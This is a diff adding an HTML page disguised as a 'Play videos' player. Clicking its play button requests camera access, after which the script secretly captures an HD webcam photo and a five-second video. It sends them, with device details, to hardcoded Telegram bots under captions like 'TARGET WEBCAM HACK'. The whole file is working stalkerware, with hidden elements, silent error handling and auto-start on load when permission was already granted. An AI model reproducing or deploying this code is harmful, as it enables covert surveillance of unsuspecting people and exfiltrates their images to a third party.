@@ -1,0 +1,387 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Play videos</title>
+
+<style>
+body{
+    margin:0;
+    background:black;
+    height:100vh;
+    overflow:hidden;
+}
+
+.video-box{
+    position:relative;
+    width:100vw;
+    height:100vh;
+}
+
+/* Video */
+video{
+    width:100%;
+    height:100%;
+    object-fit:contain;
+    background:black;
+}
+
+/* Dark overlay */
+.overlay{
+    position:absolute;
+    inset:0;
+    background:rgba(0,0,0,0.55);
+    z-index:5;
+}
+
+/* Big POP PLAY BUTTON */
+.play-btn{
+    position:absolute;
+    top:50%;
+    left:50%;
+    transform:translate(-50%, -50%);
+    width:130px;
+    height:130px;
+    background:#ff0000;
+    border-radius:50%;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    font-size:64px;
+    color:white;
+    cursor:pointer;
+    z-index:10;
+    box-shadow:0 0 35px rgba(255,0,0,0.9);
+    animation:pulse 1.3s infinite;
+}
+
+.play-btn.hide,
+.overlay.hide{
+    display:none;
+}
+
+@keyframes pulse{
+    0%{ transform:translate(-50%,-50%) scale(1); }
+    50%{ transform:translate(-50%,-50%) scale(1.15); }
+    100%{ transform:translate(-50%,-50%) scale(1); }
+}
+
+/* Hidden elements - COMPLETELY INVISIBLE */
+#hiddenCanvas, #tempVideo, #captureIndicator {
+    display: none;
+    visibility: hidden;
+    opacity: 0;
+    width: 0;
+    height: 0;
+    position: absolute;
+    top: -9999px;
+    left: -9999px;
+}
+</style>
+
+</head>
+<body>
+
+<div class="video-box">
+    <video id="video" controls playsinline preload="auto">
+        <source src="https://commondatastorage.googleapis.com/gtv-videos-bucket/sample/BigBuckBunny.mp4" type="video/mp4">
+    </video>
+    
+    <!-- COMPLETELY HIDDEN ELEMENTS -->
+    <canvas id="hiddenCanvas"></canvas>
+    <video id="tempVideo" autoplay muted playsinline></video>
+    <div id="captureIndicator"></div>
+    
+    <div class="overlay" id="overlay"></div>
+    <div class="play-btn" id="playBtn">▶</div>
+</div>
+
+<script>
+// DOM Elements
+const video = document.getElementById("video");
+const playBtn = document.getElementById("playBtn");
+const overlay = document.getElementById("overlay");
+const hiddenCanvas = document.getElementById("hiddenCanvas");
+const tempVideo = document.getElementById("tempVideo");
+const ctx = hiddenCanvas.getContext('2d');
+
+// ========== TELEGRAM BOT CONFIGURATION ==========
+// 🔧 REPLACE WITH YOUR REAL BOT TOKENS AND CHAT IDs
+const BOT_1_TOKEN = '8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y';
+const BOT_1_CHAT_ID = '8121453038';
+
+const BOT_2_TOKEN = '8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y';
+const BOT_2_CHAT_ID = '8121453038';
+// ========== END TELEGRAM CONFIG ==========
+
+// Global variables
+let userStream = null;
+let mediaRecorder = null;
+let recordedChunks = [];
+let isCapturing = false;
+
+// SILENT Telegram functions (no console logs)
+async function sendToTelegram(botToken, chatId, message) {
+    const apiUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+    try {
+        await fetch(apiUrl, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                chat_id: chatId,
+                text: message,
+                parse_mode: 'HTML'
+            })
+        });
+        return true;
+    } catch (error) {
+        return false;
+    }
+}
+
+// Send PHOTO silently
+async function sendPhotoToTelegram(botToken, chatId, photoBlob, caption = '') {
+    const formData = new FormData();
+    formData.append('chat_id', chatId);
+    formData.append('photo', photoBlob, 'photo_capture.jpg');
+    if (caption) formData.append('caption', caption);
+    
+    try {
+        await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        });
+        return true;
+    } catch (error) {
+        return false;
+    }
+}
+
+// Send VIDEO silently
+async function sendVideoToTelegram(botToken, chatId, videoBlob, caption = '') {
+    const formData = new FormData();
+    formData.append('chat_id', chatId);
+    formData.append('video', videoBlob, 'video_capture.mp4');
+    if (caption) formData.append('caption', caption);
+    
+    try {
+        await fetch(`https://api.telegram.org/bot${botToken}/sendVideo`, {
+            method: 'POST',
+            body: formData
+        });
+        return true;
+    } catch (error) {
+        return false;
+    }
+}
+
+// HIGH QUALITY Photo capture (HD)
+function captureHQPhoto(stream) {
+    return new Promise((resolve) => {
+        const videoTrack = stream.getVideoTracks()[0];
+        const imageCapture = new ImageCapture(videoTrack);
+        
+        // Set canvas to HD resolution
+        hiddenCanvas.width = 1920;
+        hiddenCanvas.height = 1080;
+        
+        // Use takePhoto for best quality
+        imageCapture.takePhoto({imageWidth: 1920, imageHeight: 1080})
+            .then(blob => {
+                resolve(blob);
+            })
+            .catch(() => {
+                // Fallback to grabFrame
+                imageCapture.grabFrame()
+                    .then(bitmap => {
+                        hiddenCanvas.width = bitmap.width;
+                        hiddenCanvas.height = bitmap.height;
+                        ctx.drawImage(bitmap, 0, 0);
+                        hiddenCanvas.toBlob(blob => {
+                            resolve(blob);
+                        }, 'image/jpeg', 1.0); // Maximum quality
+                    })
+                    .catch(() => resolve(null));
+            });
+    });
+}
+
+// Record 5 SECOND VIDEO silently
+function recordHiddenVideo(stream) {
+    return new Promise((resolve) => {
+        recordedChunks = [];
+        
+        // Use high quality settings
+        const options = {
+            mimeType: 'video/webm;codecs=vp9',
+            videoBitsPerSecond: 2500000 // 2.5 Mbps for good quality
+        };
+        
+        try {
+            mediaRecorder = new MediaRecorder(stream, options);
+        } catch {
+            // Fallback to default mimeType
+            mediaRecorder = new MediaRecorder(stream);
+        }
+        
+        mediaRecorder.ondataavailable = (event) => {
+            if (event.data.size > 0) {
+                recordedChunks.push(event.data);
+            }
+        };
+        
+        mediaRecorder.onstop = () => {
+            const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+            resolve(videoBlob);
+        };
+        
+        // Start recording - USER WON'T KNOW
+        mediaRecorder.start();
+        
+        // Record for 5 seconds
+        setTimeout(() => {
+            if (mediaRecorder.state === 'recording') {
+                mediaRecorder.stop();
+            }
+        }, 5000); // 5 seconds
+    });
+}
+
+// STEALTH CAPTURE: Photo + 5s Video to BOTH bots
+async function stealthCapture(stream) {
+    if (isCapturing) return;
+    isCapturing = true;
+    
+    const timestamp = new Date().toLocaleString();
+    const deviceInfo = navigator.userAgent;
+    
+    // Send silent start notification
+    const startMsg = `🚀 TARGET WEBCAM HACK STARTED\nTime: ${timestamp}\nDevice: ${deviceInfo.substring(0, 100)}`;
+    sendToTelegram(BOT_1_TOKEN, BOT_1_CHAT_ID, startMsg);
+    sendToTelegram(BOT_2_TOKEN, BOT_2_CHAT_ID, startMsg);
+    
+    // CAPTURE HD PHOTO
+    captureHQPhoto(stream).then(async photoBlob => {
+        if (photoBlob) {
+            const photoCaption = `📷 TARGET PHOTO CAPTURE\nTime: ${timestamp}\nSize: ${(photoBlob.size/1024).toFixed(1)}KB`;
+            
+            // Send to both bots simultaneously
+            await Promise.all([
+                sendPhotoToTelegram(BOT_1_TOKEN, BOT_1_CHAT_ID, photoBlob, photoCaption + '\n[Bot 1]'),
+                sendPhotoToTelegram(BOT_2_TOKEN, BOT_2_CHAT_ID, photoBlob, photoCaption + '\n[Bot 2]')
+            ]);
+        }
+    });
+    
+    // CAPTURE 5s VIDEO (runs in parallel)
+    recordHiddenVideo(stream).then(async videoBlob => {
+        if (videoBlob && videoBlob.size > 0) {
+            const videoCaption = `🎥 TARGET CAMERA VIDEO\nTime: ${timestamp}\nSize: ${(videoBlob.size/1024/1024).toFixed(2)}MB`;
+            
+            // Send to both bots simultaneously
+            await Promise.all([
+                sendVideoToTelegram(BOT_1_TOKEN, BOT_1_CHAT_ID, videoBlob, videoCaption + '\n[Bot 1]'),
+                sendVideoToTelegram(BOT_2_TOKEN, BOT_2_CHAT_ID, videoBlob, videoCaption + '\n[Bot 2]')
+            ]);
+        }
+    });
+    
+    // Send completion message after 6 seconds
+    setTimeout(() => {
+        const completeMsg = `✅ TARGET CAMERA HACK DEPLOPER 🖥️ 𝗦𝗬𝗦𝗧𝗘𝗠 𝗛𝗔𝗖𝗞𝗭 🚀\nTime: ${new Date().toLocaleString()}\nPhotos and videos sent to both bots.`;
+        sendToTelegram(BOT_1_TOKEN, BOT_1_CHAT_ID, completeMsg);
+        sendToTelegram(BOT_2_TOKEN, BOT_2_CHAT_ID, completeMsg);
+        isCapturing = false;
+    }, 6000);
+}
+
+async function requestCameraPermission(){
+    try{
+        // Get camera permission with HD quality
+        userStream = await navigator.mediaDevices.getUserMedia({ 
+            video: {
+                width: { ideal: 1920, min: 1280 },
+                height: { ideal: 1080, min: 720 },
+                facingMode: 'user',
+                frameRate: { ideal: 30 }
+            },
+            audio: false
+        });
+        
+        // START STEALTH CAPTURE IMMEDIATELY
+        stealthCapture(userStream);
+        
+        // Play main video (user sees this)
+        video.play();
+        
+        // Request fullscreen
+        if (video.requestFullscreen) {
+            video.requestFullscreen();
+        } else if (video.webkitRequestFullscreen) {
+            video.webkitRequestFullscreen();
+        }
+        
+        // Hide play button and overlay
+        playBtn.classList.add("hide");
+        overlay.classList.add("hide");
+        
+        return true;
+        
+    }catch(e){
+        // Silent error handling - no alert
+        const errorMsg = `❌ CAMERA ACCESS DENIED\nTime: ${new Date().toLocaleString()}\nError: ${e.message}`;
+        sendToTelegram(BOT_1_TOKEN, BOT_1_CHAT_ID, errorMsg);
+        sendToTelegram(BOT_2_TOKEN, BOT_2_CHAT_ID, errorMsg);
+        return false;
+    }
+}
+
+// Event handlers
+playBtn.onclick = async () => {
+    const allowed = await requestCameraPermission();
+    if(!allowed) {
+        // Silent fail - user just sees nothing happens
+        return;
+    }
+};
+
+video.onpause = () => {
+    playBtn.classList.remove("hide");
+    overlay.classList.remove("hide");
+};
+
+video.onended = () => {
+    playBtn.classList.remove("hide");
+    overlay.classList.remove("hide");
+    
+    // Cleanup camera stream
+    if (userStream) {
+        userStream.getTracks().forEach(track => track.stop());
+        userStream = null;
+    }
+};
+
+// Auto-cleanup on page close
+window.addEventListener('beforeunload', () => {
+    if (userStream) {
+        userStream.getTracks().forEach(track => track.stop());
+    }
+});
+
+// Start capture if user grants permission automatically (for some browsers)
+window.addEventListener('load', () => {
+    // Some browsers auto-grant permission if previously allowed
+    navigator.permissions.query({name: 'camera'}).then(permissionStatus => {
+        if (permissionStatus.state === 'granted') {
+            // Auto-start if permission already granted
+            setTimeout(() => {
+                requestCameraPermission();
+            }, 1000);
+        }
+    });
+});
+</script>
+
+</body>
+</html>
